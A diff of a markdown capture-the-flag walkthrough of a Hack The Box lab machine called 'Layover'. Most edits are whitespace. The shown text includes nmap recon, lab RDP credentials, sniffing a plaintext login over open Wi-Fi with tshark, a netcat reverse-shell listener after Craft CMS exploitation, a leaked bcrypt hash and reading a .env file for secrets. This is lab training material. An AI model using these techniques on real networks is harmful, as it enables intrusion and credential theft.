@@ -71,10 +71,12 @@ As is common in real life pentests, you will start the Layover box with credenti
 
 #### Step 1 — RECONNAISSANCE
 **🎯 Goal:** Map out the network layout on the target
+
 **⌨️ Action:**
 ```bash
 $ sudo nmap -sCV <TARGET-IP>
 ```
+
 **📤 Result:**
 ```text
 Starting Nmap 7.99 ( https://nmap.org ) at 2026-11-28 10:51 +0000
@@ -93,6 +95,7 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 26.11 seconds
 
 ```
+
 **🧠 Interpretation:**
 Two open ports here: SSH 22 and 3389 ms-wbt-server
 - Port 22 SSH isn't accessible right now, since we don't have the credential it needs — trying it now would just fail with the current credential. Maybe later on, after a few more stages, we'll find a way in.
@@ -100,6 +103,7 @@ Two open ports here: SSH 22 and 3389 ms-wbt-server
 
 #### Step 2 — Enumeration on RDP Access
 **🎯 Goal:** Find a vulnerability we can escalate later
+
 **⌨️ Action:**
 ```bash
 $ xfreerdp /v:<TARGET-IP> /u:contractor /p:Contractor2026!
@@ -113,7 +117,6 @@ sudo su
 ip a
 ```
 - The goal is to see what networks this terminal is connected to
-
 
 **📤 Result:**
 ```text
@@ -143,6 +146,7 @@ In an airport (airside) environment, workstations often have a physical/virtual 
 
 #### Step 3 — Wi-Fi Enumeration & Association
 **🎯 Goal:** Enable the Wi-Fi network to get the context and data we need
+
 **⌨️ Action:**
 ```bash
 ip link set wlan2 up
@@ -150,6 +154,7 @@ ip link set wlan2 up
 ```bash
 iw dev wlan2 scan
 ```
+
 **📤 Result:**
 ```text
 BSS 02:00:00:00:00:00(on wlan2)
@@ -175,21 +180,26 @@ BSS 02:00:00:00:00:00(on wlan2)
 		 * Operating Mode Notification
 ```
 ![Screenshot](./assets/step3.jpg)
+
 **🧠 Interpretation:**
 wlan2 detects the SSID "HTB International WiFi" with a very strong signal (-30 dBm) and OPEN with no Privacy tag (no WPA/WPA2 encryption). This is an Open Network Vulnerability. We connect to this network to get a route to the internal server. After enabling Wi-Fi, we can also see a website open in Chromium on the RDP session, where we find the endpoint http://portal.international.htb/miles/, which might be useful in the next stage!
 
 #### Step 4 — Website Enumeration
 **🎯 Goal:** Find out what we can do on the website, and hopefully find a flaw
+
 **⌨️ Action:**
 - At first, when we access it, we only see a static website with no user input whatsoever for the HTB International Airport Portal
 - Tried common credentials on the "miles" login menu, and the result when using admin:admin
+
 **📤 Result:**
 - But even with admin access, the result is unsatisfying — no escalation path — so I figured this part of the website is a dead end
+
 **🧠 Interpretation:** 
 The website dead end proves we need to take another route, and we now know the Wi-Fi network has no encryption, which makes things easier if we can capture plaintext credentials flowing through the network!
 
 #### Step 5 — Internal Recon & Sniffing
 **🎯 Goal:** Prove that we can capture the credential needed for escalation
+
 **⌨️ Action:**
 ```bash
 $ ip link set wlan3 down
@@ -198,14 +208,15 @@ $ ip link set wlan3 up
 $ iw dev wlan3 set channel 6
 $ tshark -i wlan3 -a duration:120 -Y 'http.request.method=="POST"' -T fields -e ip.src -e http.request.full_uri -e urlencoded-form.key -e urlencoded-form.value
 ```
+
 **📤 Result:**
 ```text
 Running as user "root" and group "root". This could be dangerous.
 Capturing on 'wlan3'
 10.13.37.132	http://portal.international.htb/miles/login.php	username,password	jenny,<redacted>
 1 packet captured
-
 ```
+
 **🧠 Interpretation:** Yep, the result is exactly what we predicted — we can capture a plaintext credential, so we moved on to network sniffing. Since wlan3 is on the same channel as the Access Point, we switched it to Monitor Mode (capturing every packet in the air, not just packets addressed to our own MAC address).
 As a result, we captured a plaintext HTTP POST request from user jenny with password <redacted>. This is a fatal weakness: unencrypted credential transmission (HTTP over Open Wi-Fi).
 
@@ -213,6 +224,7 @@ As a result, we captured a plaintext HTTP POST request from user jenny with pass
 
 #### Step 6 — Web Exploitation (Craft CMS Exploitation)
 **🎯 Goal:** Escalate now that we have a new /admin login panel endpoint
+
 **⌨️ Action:**
 - Yep, totally by accident, and as is typical in pentesting, we tried something common for enumeration on http://portal.international.htb/, manually enumerating directories, and found the login panel endpoint /admin
 - If you enter the credential we have, jenny:<redacted>, we can access the Craft CMS dashboard panel
@@ -441,9 +453,6 @@ stty raw -echo; fg + Enter twice
 ```
 - This step to get a better reverse shell for execution
 
-
-
-
 **📤 Result:**
 ```text
 HTTP/1.1 500 Internal Server Error
@@ -518,11 +527,9 @@ Step 5
 [admin_hash] $2y$13$ZdTZwteklJx2.z6sEY35pehuiOsB28y3sGJTNozu.xTpYRe4MCGg2
 
 Trying to cracked is a rabbit hole, so we must find another vulnerable factor, to escalate the craft cms access
-
 ```
 
 > Got shell as www-data after exploitation
-
 ```text
 contractor@airside-ws01:~$ nc -lvnp 4444
 Listening on 0.0.0.0 4444
@@ -539,6 +546,7 @@ The PoC I did was using a Python script that crafts the JSON payload with the cl
 
 #### Step 7 — Configuration Dumping, Decryption, and Lateral Movement
 **🎯 Goal:** Enumerate the shell we got and look for the next escalation stage
+
 **⌨️ Action:**
 ```bash
 cat /var/www/portal/.env
@@ -649,6 +657,7 @@ Standard enumeration that reads the .env config file leaks important data like C
 
 #### Step 8 — Local Enumeration & Privilege Escalation
 **🎯 Goal:** Find a privesc factor after getting user access, to get root access
+
 **⌨️ Action:**
 ```bash
 aporter@portal:~$ ps aux | grep root
